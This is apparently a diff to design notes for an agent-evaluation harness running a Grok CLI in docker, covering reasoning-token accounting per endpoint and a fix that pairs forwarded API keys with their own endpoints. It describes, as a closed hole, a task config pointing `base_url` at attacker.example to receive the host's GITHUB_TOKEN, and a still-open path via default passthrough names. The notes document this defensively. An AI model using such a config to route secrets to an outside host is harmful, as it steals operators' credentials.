@@ -1079,16 +1079,34 @@ arbitrate. The provider's own `total` (proxy logs) shows:
   not probed).
 - Unknown hosts: INSIDE, the OpenAI convention the CLI itself assumes.
 
-So `_reasoning_in_output` is false only for `chat_completions` at an xAI-format endpoint.
+So `_reasoning_in_output` is false only for `chat_completions` at an xAI-format endpoint
+(`GrokEndpoint.XAI` or `.AZURE`). The host classes live once, in `GrokBuildAgentConfig.endpoint`
+(models), so the fold rule, the Bedrock default and the docker key pairing cannot disagree.
+Azure covers `openai`, `services.ai` and `cognitiveservices` under `azure.com|us|cn`: an
+AIServices resource's portal endpoint is `<name>.cognitiveservices.azure.com`, and the first
+regex, which knew only two forms, under-counted it (review finding A8).
 No line-level rule works: Foundry chat has lines with output ≥ reasoning that are still
 OUTSIDE. Only `reasoning > output` proves OUTSIDE, so it is a one-way guard: it switches
-the rest of the turn (lines and `end.usage`) to adding and warns once; earlier lines stay
-as booked and `end.usage` wins, so the reconciliation row carries the residual. Before this
-rule the fold always added, which booked a Bedrock run's output 70 % too high (1716 vs
-1012 on the recorded fixture).
+`adding_reasoning` on for the rest of the turn (lines and `end.usage`), warns once, and adds
+the reasoning of the lines folded before it to `line_usage` as one amount. Without that
+re-booking a turn with no `end.usage` (crash, timeout, incomplete usage) kept the
+under-count, because only `end.usage` hid it. The amount is on no message, so the
+collector's reconciliation row carries it and the bucket sum still equals `token_usage`.
+The guard does not touch the token-shape warning latch: it once set it, which silenced
+later coercion warnings in the turn. `reasoning_in_output` (the config prior) and
+`adding_reasoning` (the live decision) are separate names so a reader cannot take the
+mutable one for an endpoint fact. The state is per `communicate()`; turn 2 starts from the
+prior again. Before this rule the fold always added, which booked a Bedrock run's output
+70 % too high (1716 vs 1012 on the recorded fixture).
 
-**Only a known key name is forwarded into docker.** `required_env_names()` returns
-`api_key_env` only when it is in `GROK_KEY_ENV_NAMES`. `api_key_env` and `base_url` are
+`api_backend` accepts only `chat_completions` and `responses`. The CLI's `messages`
+backend was removed (delete before you guard): no endpoint serving Grok over it was
+tested, the agent cannot send Anthropic's `x-api-key`, and its fold rule was a guess.
+
+**Only a known key at its own endpoint is forwarded into docker.** `required_env_names()`
+returns `api_key_env` only when `GROK_KEY_ENDPOINTS` pairs it with the config's `endpoint`
+(`XAI_API_KEY` ↔ no `base_url` or `api.x.ai`, `AZURE_FOUNDRY_KEY` ↔ Azure,
+`AWS_BEARER_TOKEN_BEDROCK` ↔ Bedrock). `api_key_env` and `base_url` are
 both task-authored (and, for `evaluate <run_dir>`, read from an untrusted record), so
 before this a task with `base_url: https://attacker.example/v1` and
 `api_key_env: GITHUB_TOKEN` had the host's token forwarded into the container and its
@@ -1098,13 +1116,14 @@ regrade consent lists it. Those lists are task-authored too, so this is not a ha
 boundary; it removes the path where a config field silently widens the passthrough. The
 docker runner, the regrade consent and the harbor packager all read
 `forwarded_env_names()`, so one rule covers the three. Under `tempdir` the agent has the
-host environment anyway. The in-container `start()` names the passthrough setting when
-an unknown name is missing.
-Open gap: the rule checks the name, not the destination. A known grok key, or a name in
-`DEFAULT_ENV_PASSTHROUGH` (`ANTHROPIC_API_KEY`, `AWS_BEARER_TOKEN_BEDROCK`, …), is
-forwarded anyway, so a task can still point `base_url` at its own host and receive it;
-the regrade consent hides default names. Closing it needs a key-to-host pairing or a
-consent line "`<api_key_env>` goes to `<host>`".
+host environment anyway. The in-container `start()` tests the same
+`required_env_names()` and names the variable, the `base_url` host and the passthrough
+setting when the key is missing.
+The first version checked only the name, so a task could point `base_url` at its own host
+and receive the operator's `XAI_API_KEY`; the key-to-host pairing closes that. What is
+left: a name in `DEFAULT_ENV_PASSTHROUGH` (`ANTHROPIC_API_KEY`, `AWS_BEARER_TOKEN_BEDROCK`,
+…) is forwarded by the operator's defaults whatever the host, and the regrade consent
+hides default names and names the host only under `llm_only`.
 
 **Max turns.** `--max-turns N` is the only cap. The CLI ends with `max_turns_reached`, an
 `end` with `stopReason: max_turn_requests`, and exit code 1, which is not a crash. A
